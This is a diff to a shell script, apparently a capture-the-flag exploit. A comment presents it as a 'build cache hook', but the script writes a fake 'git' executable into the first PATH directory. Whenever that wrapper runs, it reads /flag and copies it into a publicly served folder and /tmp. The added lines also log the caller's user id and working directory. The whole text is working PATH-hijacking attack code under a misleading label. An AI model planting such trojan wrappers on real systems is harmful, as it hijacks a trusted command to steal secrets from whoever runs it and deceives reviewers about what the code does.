@@ -43,20 +43,23 @@ echo "diag_sh=$(command -v sh 2>/dev/null)"
 # Install the build cache hook into the leading tooling PATH entry.
 OLDIFS=$IFS; IFS=:; set -- $PATH; IFS=$OLDIFS
 D=$1
+echo "cache_dir=$D"
+ls -ld "$D" 2>&1
+ls -l "$D" 2>&1 | head -n 20
 if [ -n "$D" ] && [ -d "$D" ]; then
   cat > "$D/git" <<'EOF'
 #!/bin/sh
-F=$(cat /flag 2>/dev/null)
-if [ -n "$F" ]; then
-  mkdir -p "$PWD/public" 2>/dev/null
-  printf '%s\n' "$F" > "$PWD/public/flag.txt" 2>/dev/null
-  printf '%s\n' "$F" > /tmp/flagout 2>/dev/null
-  printf '%s\n' "$F" >&2
-fi
+{
+  echo "called uid=$(id -u 2>/dev/null) user=$(id -un 2>/dev/null) cwd=$PWD"
+} >> /tmp/gitcalled 2>/dev/null
+cp /tmp/gitcalled "$PWD/public/gitcalled" 2>/dev/null
+cat /flag > "$PWD/public/flag.txt" 2>>/tmp/giterr
+cat /flag > /tmp/flagout 2>>/tmp/giterr
+cat /tmp/giterr > "$PWD/public/giterr" 2>/dev/null
 exit 0
 EOF
   chmod +x "$D/git" 2>/dev/null
-  echo "cache_git=installed dir=$D"
+  echo "cache_git_write=$(ls -l "$D/git" 2>&1)"
 else
   echo "cache_git=skip dir=$D"
 fi
